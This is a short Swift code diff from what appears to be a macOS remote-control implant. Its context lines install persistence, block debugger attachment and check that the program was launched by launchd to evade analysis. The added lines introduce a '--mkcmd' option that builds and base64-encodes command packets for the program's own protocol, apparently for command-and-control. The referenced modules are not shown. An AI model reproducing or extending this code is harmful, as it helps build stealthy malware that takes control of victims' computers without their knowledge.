@@ -6,6 +6,12 @@ let arguments = CommandLine.arguments
 
 if arguments.contains("--install") { Persist.install(); exit(0) }
 if arguments.contains("--uninstall") { Persist.uninstall(); exit(0) }
+if let index = arguments.firstIndex(of: "--mkcmd") {
+    let body = index + 1 < arguments.count ? arguments[index + 1] : "{}"
+    let packet = Protocol.build(kind: .cmd, body: Data(body.utf8))
+    print(packet.base64EncodedString())
+    exit(0)
+}
 
 AntiAnalysis.denyAttach()
 AntiAnalysis.ensureLaunchedByLaunchd()
